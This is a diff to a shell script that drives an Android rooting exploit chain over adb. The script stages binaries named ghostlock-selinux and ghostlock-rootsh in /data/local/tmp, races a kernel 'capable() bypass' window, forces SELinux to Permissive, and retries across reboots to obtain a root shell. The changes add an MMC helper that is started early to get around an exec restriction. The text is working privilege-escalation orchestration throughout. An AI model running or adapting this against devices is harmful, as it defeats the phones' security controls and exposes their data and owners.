@@ -41,6 +41,16 @@ stage2(){ adb shell "cd /data/local/tmp && rm -f rootshell_up; nohup ./$1 > /dat
 
 boot_id(){ timeout 12 adb shell cat /proc/sys/kernel/random/boot_id 2>/dev/null | tr -d '\r'; }
 
+# The MMC helper must be exec'd BEFORE the capable hook is emptied:
+# PathTrust blocks exec from /data once the capable() bypass is active
+# (verified: "setsid: exec ./mmc_one: Operation not permitted" in a live
+# window). Re-start it on every boot the cycle touches.
+helper_running(){ timeout 12 adb shell 'pgrep -x mmc_one >/dev/null 2>&1' >/dev/null 2>&1; }
+start_helper(){
+  helper_running && return 0
+  adb shell 'cd /data/local/tmp && (setsid ./mmc_one > mmc_one.log 2>&1 &); exit 0' >/dev/null 2>&1
+}
+
 stage2_retry_window(){ # $1 seconds, $2 expected boot_id, $3 retry interval (s)
   # Keep re-launching the stage-2 variant inside the window: a single
   # attempt often misses; the phone reboots ~40 s after stage 1, so retry
@@ -78,8 +88,10 @@ cycle(){
   wait_dev || { log "no device"; return 1; }
   boot_done || true
   adb shell 'rm -f /data/local/tmp/ghost_written /data/local/tmp/selinux.log /data/local/tmp/rootshell_up /data/local/tmp/.rootsh /data/local/tmp/.rootsh2 /data/local/tmp/root_ok /data/local/tmp/root_proof; sync' >/dev/null 2>&1
+  start_helper
   log "memory gate"
   timeout 330 adb shell 'sh /data/local/tmp/wait_mem.sh 45000 100' >/dev/null 2>&1
+  start_helper
   # Capable-first: ghostlock-rootsh2 wins reliably on a fresh boot, while
   # stage 1 (selinux_enforcing=0) tends to panic the phone ~40 s later. Win
   # the capable window first, then run stage 1 inside it; the pre-started
@@ -97,6 +109,7 @@ cycle(){
     return 0
   fi
   log "capable-first missed; stage 1 first fallback"
+  start_helper
   adb shell 'nohup /data/local/tmp/ghostlock-selinux > /data/local/tmp/selinux.log 2>&1 &' >/dev/null 2>&1
   timeout 100 adb shell 'i=0; while [ $i -lt 75 ]; do [ -f /data/local/tmp/ghost_written ] && break; sleep 1; i=$((i+1)); done' >/dev/null 2>&1
   if [ "$(state)" != "device" ]; then
@@ -105,6 +118,7 @@ cycle(){
   fi
   local g2; g2=$(ge)
   if [ "$g2" != "Permissive" ]; then log "stage 1 lost (GE=${g2:-offline})"; return 1; fi
+  start_helper   # stage 1 may have won on a boot the helper is not on
   bid=$(boot_id)
   log "permissive; stage 2 (capable) boot=${bid:-?}"
   stage2 ghostlock-rootsh
